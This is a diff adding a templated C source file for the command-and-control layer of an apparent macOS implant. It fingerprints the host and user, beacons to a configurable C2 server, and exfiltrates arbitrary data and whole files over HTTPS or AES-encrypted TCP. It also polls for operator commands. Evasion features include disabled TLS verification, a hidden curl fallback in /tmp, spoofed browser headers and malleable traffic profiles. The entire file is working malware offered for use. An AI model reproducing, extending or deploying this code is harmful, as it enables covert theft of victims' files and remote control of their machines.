@@ -1,0 +1,686 @@
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+#include "hotpatch.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+#include <dlfcn.h>
+
+{% set has_tcp  = "tcp"  in config.transports %}
+{% set has_http = "http" in config.transports %}
+
+/* ══════════ Transport vtable ══════════ */
+static const transport_t *_tr_list[TR_MAX];
+static int _tr_count  = 0;
+static int _tr_active = 0;
+
+static char _primary_host[256] = {0};
+static int  _primary_port      = 0;
+static int  _primary_http_port = 0;
+
+void tr_register(const transport_t *t) {
+    if (_tr_count < TR_MAX) _tr_list[_tr_count++] = t;
+}
+
+void tr_set_active(int idx) {
+    if (idx >= 0 && idx < _tr_count) _tr_active = idx;
+}
+
+int tr_failover(void) {
+    if (_tr_count <= 1) return 0;
+    if (!_primary_host[0] && g_hp.c2_host[0])
+        strncpy(_primary_host, (const char *)g_hp.c2_host, sizeof(_primary_host) - 1);
+    if (!_primary_port)      _primary_port      = g_hp.c2_port;
+    if (!_primary_http_port) _primary_http_port = g_hp.http_port;
+    _tr_active = (_tr_active + 1) % _tr_count;
+    if (_tr_active == 0) {
+        strncpy((char *)g_hp.c2_host, _primary_host, sizeof(g_hp.c2_host) - 1);
+        g_hp.c2_port   = _primary_port;
+        g_hp.http_port = _primary_http_port;
+        return 1;
+    }
+    return 1;
+}
+
+#ifdef HTTP_TRANSPORT
+
+{% set _c2h = config.c2_host | default('') %}
+{% if _c2h in ('127.0.0.1', 'localhost', '::1') %}
+#define HT_SSL   0
+{% else %}
+#define HT_SSL   1
+{% endif %}
+#define HT_AUTH_TOKEN "{{ config.http_auth_token | default('') }}"
+
+{% set mp = config.malleable_profile | default('default') %}
+{% if mp and mp != 'default' %}
+#define HT_MALLEABLE     1
+#define HT_POLL_URI      "{{ config.malleable_poll_uri }}"
+#define HT_EXFIL_URI     "{{ config.malleable_exfil_uri }}"
+{% set poll_hdrs  = config.malleable_poll_headers  | default([]) %}
+{% set exfil_hdrs = config.malleable_exfil_headers | default([]) %}
+#define HT_POLL_EXTRA_HDRS  "{% for h in poll_hdrs %}{{ h[0] }}: {{ h[1] }}\r\n{% endfor %}"
+#define HT_EXFIL_EXTRA_HDRS "{% for h in exfil_hdrs %}{{ h[0] }}: {{ h[1] }}\r\n{% endfor %}"
+{% else %}
+#define HT_MALLEABLE     0
+{% endif %}
+
+static char g_ht_sid[17] = {0};
+static int  g_ht_ident   = 0;
+
+static void ht_init_sid(void) {
+    if (g_ht_sid[0]) return;
+    char h[64] = {0}, u[64] = {0};
+    gethostname(h, sizeof(h) - 1);
+    const char *eu = getenv("USER");
+    if (eu) strncpy(u, eu, sizeof(u) - 1);
+    unsigned long long v = 5381;
+    for (char *p = h; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    for (char *p = u; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    v = ((v << 5) + v) + (unsigned long long)getpid();
+    snprintf(g_ht_sid, 17, "%016llx", v);
+}
+
+/* ── libssl dynamic loader (HTTPS without curl binary) ─────────────────── */
+#if HT_SSL
+struct _hn_ssl_ctx; struct _hn_ssl; struct _hn_ssl_meth;
+typedef struct _hn_ssl_ctx  _HN_SSL_CTX;
+typedef struct _hn_ssl      _HN_SSL;
+typedef struct _hn_ssl_meth _HN_SSL_METH;
+
+static void *_hn_slib   = NULL;
+static int   _hn_stried = 0;
+static _HN_SSL_CTX  *(*_hn_CTX_new)(const _HN_SSL_METH *) = NULL;
+static void          (*_hn_CTX_free)(_HN_SSL_CTX *)        = NULL;
+static _HN_SSL       *(*_hn_SSL_new)(_HN_SSL_CTX *)        = NULL;
+static void          (*_hn_SSL_free)(_HN_SSL *)            = NULL;
+static int           (*_hn_set_fd)(_HN_SSL *, int)         = NULL;
+static int           (*_hn_connect)(_HN_SSL *)             = NULL;
+static int           (*_hn_write)(_HN_SSL *, const void *, int) = NULL;
+static int           (*_hn_read)(_HN_SSL *, void *, int)   = NULL;
+static const _HN_SSL_METH *(*_hn_meth)(void)               = NULL;
+static void          (*_hn_CTX_sv)(_HN_SSL_CTX *, int, void*) = NULL;
+
+static int _hn_ssl_load(void) {
+    if (_hn_stried) return _hn_slib != NULL;
+    _hn_stried = 1;
+#ifdef __APPLE__
+    /* macOS 15+ (Sequoia) aborts on dlopen(libcrypto) via its new crypto
+       enforcement. Always fall through to the curl fallback on macOS, which
+       uses Apple's own native TLS (/usr/bin/curl). */
+    return 0;
+#endif
+    /* macOS OpenSSL dylib names */
+    const char *n[] = {
+        "libssl.3.dylib", "libssl.1.1.dylib", "libssl.dylib",
+        /* Homebrew paths */
+        "/opt/homebrew/lib/libssl.3.dylib",
+        "/usr/local/lib/libssl.3.dylib",
+        NULL
+    };
+    for (int i = 0; n[i]; i++) {
+        _hn_slib = dlopen(n[i], RTLD_LAZY | RTLD_LOCAL);
+        if (_hn_slib) break;
+    }
+    if (!_hn_slib) return 0;
+#define _LS(s,a) *((void**)&_hn_##s) = dlsym(_hn_slib, a)
+    _LS(CTX_new,  "SSL_CTX_new");  _LS(CTX_free, "SSL_CTX_free");
+    _LS(SSL_new,  "SSL_new");      _LS(SSL_free, "SSL_free");
+    _LS(set_fd,   "SSL_set_fd");   _LS(connect,  "SSL_connect");
+    _LS(write,    "SSL_write");    _LS(read,     "SSL_read");
+    _LS(meth,     "TLS_client_method");
+    _LS(CTX_sv,   "SSL_CTX_set_verify");
+#undef _LS
+    return _hn_CTX_new && _hn_connect;
+}
+#endif /* HT_SSL */
+
+/* ── Native TCP connect ────────────────────────────────────────────────── */
+static int _hn_tcp_connect(const char *host, int port) {
+    struct addrinfo hints = {0}, *res = NULL;
+    hints.ai_family   = AF_UNSPEC;
+    hints.ai_socktype = SOCK_STREAM;
+    char ps[8]; snprintf(ps, sizeof(ps), "%d", port);
+    if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) return -1;
+    int s = socket(res->ai_family, SOCK_STREAM, res->ai_protocol);
+    if (s >= 0) {
+        struct timeval tv = {15, 0};
+        setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+        setsockopt(s, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+        if (connect(s, res->ai_addr, res->ai_addrlen) != 0) { close(s); s = -1; }
+    }
+    freeaddrinfo(res);
+    return s;
+}
+
+/* ── Parse HTTP response ───────────────────────────────────────────────── */
+static char *_hn_parse_resp(char *rbuf, int rlen, int *out_len) {
+    if (out_len) *out_len = 0;
+    rbuf[rlen] = '\0';
+    char *split = strstr(rbuf, "\r\n\r\n");
+    if (!split) return NULL;
+    int hdrlen = (int)(split - rbuf);
+    split += 4;
+    int status = 0; sscanf(rbuf, "HTTP/%*d.%*d %d", &status);
+    if (status && (status < 200 || status >= 300)) return NULL;
+    int clen = -1;
+    for (int i = 0; i < hdrlen - 14; i++) {
+        if ((rbuf[i]|0x20)=='c' && (rbuf[i+7]=='-') && (rbuf[i+14]==':') &&
+            (rbuf[i+1]|0x20)=='o' && (rbuf[i+8]|0x20)=='l') {
+            const char *v = rbuf + i + 15;
+            while (*v == ' ') v++;
+            clen = atoi(v);
+            break;
+        }
+    }
+    int body_avail = (int)(rbuf + rlen - split);
+    int body_len   = (clen >= 0 && clen < body_avail) ? clen : body_avail;
+    char *result   = (char *)malloc(body_len + 1);
+    if (!result) return NULL;
+    memcpy(result, split, body_len);
+    result[body_len] = '\0';
+    if (out_len) *out_len = body_len;
+    return result;
+}
+
+/* ── Build HTTP request headers ────────────────────────────────────────── */
+static int _hn_build_hdr(char *buf, int bufsz, const char *method, const char *path,
+                          const char *host_hdr, const char *extra_hdrs, int body_len) {
+    int p = snprintf(buf, bufsz,
+        "%s %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\nUser-Agent: Mozilla/5.0\r\n",
+        method, path, host_hdr);
+    if (extra_hdrs) {
+        char ec[512]; strncpy(ec, extra_hdrs, sizeof(ec)-1); ec[sizeof(ec)-1] = '\0';
+        char *line = ec;
+        while (line && *line && p < bufsz - 4) {
+            char *end = strstr(line, "\r\n");
+            if (end) *end = '\0';
+            if (*line) p += snprintf(buf+p, bufsz-p, "%s\r\n", line);
+            if (end) line = end + 2; else break;
+        }
+    }
+    if (body_len > 0) p += snprintf(buf+p, bufsz-p, "Content-Length: %d\r\n", body_len);
+    p += snprintf(buf+p, bufsz-p, "\r\n");
+    return p;
+}
+
+/* ── Main native HTTP transport ─────────────────────────────────────────── */
+static char *ht_request_native(const char *path, const char *extra_hdrs,
+                                const void *body, int blen, int *resp_len) {
+    if (resp_len) *resp_len = 0;
+    const char *host_hdr = (const char *)g_hp.c2_host;
+    int port = g_hp.http_port;
+    const char *method = (body && blen > 0) ? "POST" : "GET";
+
+    char hdr[4096];
+    int hlen = _hn_build_hdr(hdr, sizeof(hdr), method, path, host_hdr, extra_hdrs, blen);
+
+#if HT_SSL
+    if (_hn_ssl_load()) {
+        int sock = _hn_tcp_connect(host_hdr, port);
+        if (sock >= 0) {
+            _HN_SSL_CTX *ctx = _hn_CTX_new(_hn_meth());
+            if (ctx) {
+                if (_hn_CTX_sv) _hn_CTX_sv(ctx, 0 /* SSL_VERIFY_NONE */, NULL);
+                _HN_SSL *ssl = _hn_SSL_new(ctx);
+                if (ssl && _hn_set_fd(ssl, sock) > 0 && _hn_connect(ssl) > 0) {
+                    _hn_write(ssl, hdr, hlen);
+                    if (body && blen > 0) {
+                        const char *bp = (const char *)body; int sent = 0;
+                        while (sent < blen) {
+                            int n = _hn_write(ssl, bp + sent, blen - sent);
+                            if (n <= 0) break; sent += n;
+                        }
+                    }
+                    int cap = 65536, rlen = 0;
+                    char *rbuf = (char *)malloc(cap);
+                    if (rbuf) {
+                        while (1) {
+                            if (rlen + 4096 >= cap) {
+                                char *nb = (char *)realloc(rbuf, cap * 2);
+                                if (!nb) break; rbuf = nb; cap *= 2;
+                            }
+                            int n = _hn_read(ssl, rbuf + rlen, cap - rlen - 1);
+                            if (n <= 0) break; rlen += n;
+                        }
+                        char *result = _hn_parse_resp(rbuf, rlen, resp_len);
+                        free(rbuf);
+                        if (ssl) _hn_SSL_free(ssl);
+                        _hn_CTX_free(ctx);
+                        close(sock);
+                        if (result) return result;
+                    }
+                }
+                if (ssl) _hn_SSL_free(ssl);
+                _hn_CTX_free(ctx);
+            }
+            close(sock);
+        }
+    }
+    goto curl_fallback;
+#else
+    {
+        int sock = _hn_tcp_connect(host_hdr, port);
+        if (sock < 0) return NULL;
+        send(sock, hdr, hlen, 0);
+        if (body && blen > 0) {
+            const char *bp = (const char *)body; int sent = 0;
+            while (sent < blen) {
+                int n = (int)send(sock, bp + sent, blen - sent, 0);
+                if (n <= 0) break; sent += n;
+            }
+        }
+        int cap = 65536, rlen = 0;
+        char *rbuf = (char *)malloc(cap);
+        if (!rbuf) { close(sock); return NULL; }
+        while (1) {
+            if (rlen + 4096 >= cap) {
+                char *nb = (char *)realloc(rbuf, cap * 2);
+                if (!nb) break; rbuf = nb; cap *= 2;
+            }
+            int n = (int)recv(sock, rbuf + rlen, cap - rlen - 1, 0);
+            if (n <= 0) break; rlen += n;
+        }
+        close(sock);
+        char *result = _hn_parse_resp(rbuf, rlen, resp_len);
+        free(rbuf);
+        return result;
+    }
+#endif
+
+#if HT_SSL
+curl_fallback:;
+    {
+        char url[512];
+        snprintf(url, sizeof(url), "https://%s:%d%s", host_hdr, port, path);
+        char tmpfile[] = "/tmp/.ht_XXXXXX";
+        int tfd = mkstemp(tmpfile); if (tfd < 0) return NULL; close(tfd);
+        char bodyfile[] = "/tmp/.htb_XXXXXX"; int bfd = -1;
+        if (body && blen > 0) {
+            bfd = mkstemp(bodyfile);
+            if (bfd >= 0) { write(bfd, body, blen); close(bfd); }
+        }
+        char cmd[2048]; int pos = 0;
+        pos += snprintf(cmd+pos, sizeof(cmd)-pos,
+            "curl -sk --max-time 15 -o '%s'", tmpfile);
+        if (extra_hdrs && extra_hdrs[0]) {
+            char ec[512]; strncpy(ec, extra_hdrs, sizeof(ec)-1); ec[sizeof(ec)-1] = '\0';
+            char *line = ec;
+            while (line && *line) {
+                char *end = strstr(line, "\r\n"); if (end) *end = '\0';
+                if (*line) pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -H '%s'", line);
+                if (end) line = end + 2; else break;
+            }
+        }
+        if (body && blen > 0 && bfd >= 0)
+            pos += snprintf(cmd+pos, sizeof(cmd)-pos,
+                " -X POST --data-binary @'%s'", bodyfile);
+        snprintf(cmd+pos, sizeof(cmd)-pos, " '%s' 2>/dev/null", url);
+        int rc = system(cmd);
+        if (bfd >= 0) unlink(bodyfile);
+        if (rc != 0) { unlink(tmpfile); return NULL; }
+        FILE *f = fopen(tmpfile, "rb"); unlink(tmpfile);
+        if (!f) return NULL;
+        fseek(f, 0, SEEK_END); long sz = ftell(f); fseek(f, 0, SEEK_SET);
+        char *buf = (char *)calloc(1, sz + 1);
+        if (buf && sz > 0) fread(buf, 1, sz, f);
+        fclose(f);
+        if (resp_len) *resp_len = (int)sz;
+        return buf;
+    }
+#endif
+}
+
+static const transport_t _tr_http = { "http", ht_request_native };
+
+static void _tr_register_all(void) {
+    if (_tr_count > 0) return;
+    tr_register(&_tr_http);
+}
+
+static char *_tr_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+    _tr_register_all();
+    char *r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+    if (r) return r;
+    if (_tr_count <= 1) return NULL;
+    int orig = _tr_active;
+    for (int i = 1; i < _tr_count; i++) {
+        _tr_active = (orig + i) % _tr_count;
+        r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+        if (r) return r;
+    }
+    _tr_active = orig;
+    return NULL;
+}
+
+static void ht_send_ident(void) {
+    char h[64] = {0}, u[64] = {0};
+    gethostname(h, sizeof(h) - 1);
+    const char *eu = getenv("USER");
+    if (eu) strncpy(u, eu, sizeof(u) - 1);
+    char body[200];
+    int blen = snprintf(body, sizeof(body), "%s\n%s\nmacos", h, u);
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: IDENT\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_EXFIL_EXTRA_HDRS
+#endif
+        , g_ht_sid, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, body, blen, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, body, blen, NULL);
+#endif
+    if (r) { free(r); g_ht_ident = 1; }
+}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+    ht_init_sid();
+    if (!g_ht_ident) ht_send_ident();
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: %s\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_EXFIL_EXTRA_HDRS
+#endif
+        , g_ht_sid, tag, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, data, data_len, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, data, data_len, NULL);
+#endif
+    if (r) free(r);
+}
+
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+void exfil_poll_cmd(void) {
+    if (c2_cmd_is_pending()) return;
+    ht_init_sid();
+    if (!g_ht_sid[0]) return;
+    if (!g_ht_ident) { ht_send_ident(); return; }
+    char path[128];
+#if HT_MALLEABLE
+    {
+        const char *ph = strstr(HT_POLL_URI, "{sid}");
+        if (ph) {
+            int pre = (int)(ph - HT_POLL_URI);
+            snprintf(path, sizeof(path), "%.*s%s%s", pre, HT_POLL_URI, g_ht_sid, ph + 5);
+        } else {
+            snprintf(path, sizeof(path), "%s?s=%s", HT_POLL_URI, g_ht_sid);
+        }
+    }
+#else
+    snprintf(path, sizeof(path), "/api/config/%s", g_ht_sid);
+#endif
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs), "X-ID: %s\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_POLL_EXTRA_HDRS
+#endif
+        , g_ht_sid, HT_AUTH_TOKEN);
+    int resp_sz = 0;
+    char *resp = _tr_request(path, hdrs, NULL, 0, &resp_sz);
+    if (!resp || resp_sz == 0) { free(resp); return; }
+    if (resp_sz == 7 && memcmp(resp, "REIDENT", 7) == 0) {
+        g_ht_ident = 0; free(resp); return;
+    }
+    if (resp[0]) c2_cmd_set(resp);
+    free(resp);
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz; (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+
+#elif defined(TCP_TRANSPORT)
+
+/* ══════════ TCP transport ══════════ */
+#include <pthread.h>
+#include <fcntl.h>
+#include <errno.h>
+#include "c2_aes.h"
+
+#define EXFIL_HOST "{{ config.c2_host }}"
+#define EXFIL_PORT {{ config.c2_exfil_port | default(4445) }}
+
+static const unsigned char _tk[] = {{ config.transport_key }};
+
+static int             g_exfil_sock = -1;
+static pthread_mutex_t g_exfil_lock = PTHREAD_MUTEX_INITIALIZER;
+static char            _cmd_accum[512];
+static int             _cmd_accum_pos = 0;
+static aes256_ctr_t    _ctr_send;
+static aes256_ctr_t    _ctr_recv;
+static int             _ctr_ready = 0;
+
+static void exfil_lock(void)   { pthread_mutex_lock(&g_exfil_lock); }
+static void exfil_unlock(void) { pthread_mutex_unlock(&g_exfil_lock); }
+
+static void exfil_close_locked(void) {
+    if (g_exfil_sock >= 0) { close(g_exfil_sock); g_exfil_sock = -1; }
+    _ctr_ready = 0;
+}
+
+static int exfil_send_locked(const char *buf, int len) {
+    char *tmp = (char *)malloc(len);
+    if (!tmp) return 0;
+    memcpy(tmp, buf, len);
+    if (_ctr_ready)
+        aes256_ctr_crypt(&_ctr_send, (uint8_t *)tmp, len);
+    int sent = 0;
+    while (sent < len) {
+        int r = (int)send(g_exfil_sock, tmp + sent, len - sent, MSG_NOSIGNAL);
+        if (r <= 0) { free(tmp); return 0; }
+        sent += r;
+    }
+    free(tmp);
+    return 1;
+}
+
+static void exfil_send_ident_locked(void);
+
+static int exfil_ensure_connected(void) {
+    if (g_exfil_sock >= 0) return 1;
+    char _port_str[8];
+    snprintf(_port_str, sizeof(_port_str), "%d", EXFIL_PORT);
+    struct addrinfo _hints, *_res;
+    memset(&_hints, 0, sizeof(_hints));
+    _hints.ai_family   = AF_UNSPEC;
+    _hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo(EXFIL_HOST, _port_str, &_hints, &_res) != 0) return 0;
+    int s = socket(_res->ai_family, SOCK_STREAM, 0);
+    if (s < 0) { freeaddrinfo(_res); return 0; }
+    if (connect(s, _res->ai_addr, _res->ai_addrlen) != 0) {
+        freeaddrinfo(_res); close(s); return 0;
+    }
+    freeaddrinfo(_res);
+    g_exfil_sock = s;
+    _cmd_accum_pos = 0;
+    /* Send transport key fingerprint + nonces for AES-CTR setup */
+    {
+        unsigned char nonces[32];
+        FILE *rng = fopen("/dev/urandom", "rb");
+        if (rng) { fread(nonces, 1, 32, rng); fclose(rng); }
+        else { for (int i = 0; i < 32; i++) nonces[i] = (unsigned char)i; }
+        aes256_ctr_init(&_ctr_send, _tk, nonces);
+        aes256_ctr_init(&_ctr_recv, _tk, nonces + 16);
+        _ctr_ready = 1;
+        unsigned char handshake[36];
+        memcpy(handshake, _tk, 4);
+        memcpy(handshake + 4, nonces, 32);
+        send(g_exfil_sock, handshake, 36, MSG_NOSIGNAL);
+    }
+    exfil_send_ident_locked();
+    return 1;
+}
+
+static void exfil_send_ident_locked(void) {
+    char hostname[64] = "unknown", username[64] = "unknown";
+    gethostname(hostname, sizeof(hostname) - 1);
+    const char *u = getenv("USER");
+    if (!u) u = getenv("LOGNAME");
+    if (u) strncpy(username, u, sizeof(username) - 1);
+    const char *os_type = "macos";
+    char body[200];
+    int  blen = snprintf(body, sizeof(body), "%s\n%s\n%s", hostname, username, os_type);
+    char hdr[64];
+    int  hlen = snprintf(hdr, sizeof(hdr), "<<<IDENT:%d>>>\n", blen);
+    const char foot[] = "<<<END>>>\n";
+    exfil_send_locked(hdr,  hlen);
+    exfil_send_locked(body, blen);
+    exfil_send_locked(foot, (int)(sizeof(foot) - 1));
+}
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+    exfil_lock();
+    char header[128];
+    int hlen = snprintf(header, sizeof(header), "<<<%.64s:%d>>>\n", tag, data_len);
+    const char footer[] = "<<<END>>>\n";
+    for (int attempt = 0; attempt < 2; attempt++) {
+        if (!exfil_ensure_connected()) break;
+        if (exfil_send_locked(header, hlen) &&
+            exfil_send_locked(data,   data_len) &&
+            exfil_send_locked(footer, (int)(sizeof(footer) - 1)))
+            break;
+        exfil_close_locked();
+    }
+    exfil_unlock();
+}
+
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+void exfil_poll_cmd(void) {
+    if (c2_cmd_is_pending()) return;
+    exfil_lock();
+    if (g_exfil_sock < 0) {
+        exfil_ensure_connected();
+        exfil_unlock(); return;
+    }
+    char peek;
+    int r = (int)recv(g_exfil_sock, &peek, 1, MSG_PEEK | MSG_DONTWAIT);
+    if (r == 0) { exfil_close_locked(); exfil_unlock(); return; }
+    if (r < 0 && errno != EAGAIN && errno != EWOULDBLOCK) { exfil_close_locked(); exfil_unlock(); return; }
+    if (r < 0) { exfil_unlock(); return; }
+    char buf[512];
+    int n = (int)recv(g_exfil_sock, buf, sizeof(buf) - _cmd_accum_pos - 1, MSG_DONTWAIT);
+    if (n <= 0) {
+        exfil_close_locked();
+        _cmd_accum_pos = 0;
+        exfil_unlock();
+        return;
+    }
+    exfil_unlock();
+    if (_ctr_ready)
+        aes256_ctr_crypt(&_ctr_recv, (uint8_t *)buf, n);
+    if (_cmd_accum_pos + n >= (int)sizeof(_cmd_accum))
+        _cmd_accum_pos = 0;
+    memcpy(_cmd_accum + _cmd_accum_pos, buf, n);
+    _cmd_accum_pos += n;
+    _cmd_accum[_cmd_accum_pos] = '\0';
+    while (1) {
+        char *s = strstr(_cmd_accum, "<<<CMD:");
+        if (!s) { _cmd_accum_pos = 0; return; }
+        char *e = strstr(s + 7, ">>>");
+        if (!e) {
+            int remain = _cmd_accum_pos - (int)(s - _cmd_accum);
+            memmove(_cmd_accum, s, remain);
+            _cmd_accum_pos = remain;
+            return;
+        }
+        int cmd_len = (int)(e - (s + 7));
+        if (cmd_len > 0 && cmd_len < 512) {
+            char cmd[512];
+            memcpy(cmd, s + 7, cmd_len);
+            cmd[cmd_len] = '\0';
+            c2_cmd_set(cmd);
+        }
+        int consumed = (int)((e + 3) - _cmd_accum);
+        if (consumed < _cmd_accum_pos && _cmd_accum[consumed] == '\n') consumed++;
+        int remain = _cmd_accum_pos - consumed;
+        if (remain > 0) memmove(_cmd_accum, _cmd_accum + consumed, remain);
+        _cmd_accum_pos = remain;
+        if (remain <= 0) return;
+    }
+}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz; (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+
+#else /* no transport */
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    (void)tag; (void)data; (void)data_len;
+}
+void c2_exfil_file(const char *tag, const char *filepath) {
+    (void)tag; (void)filepath;
+}
+void exfil_poll_cmd(void) {}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz; (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+
+#endif /* HTTP_TRANSPORT / TCP_TRANSPORT */
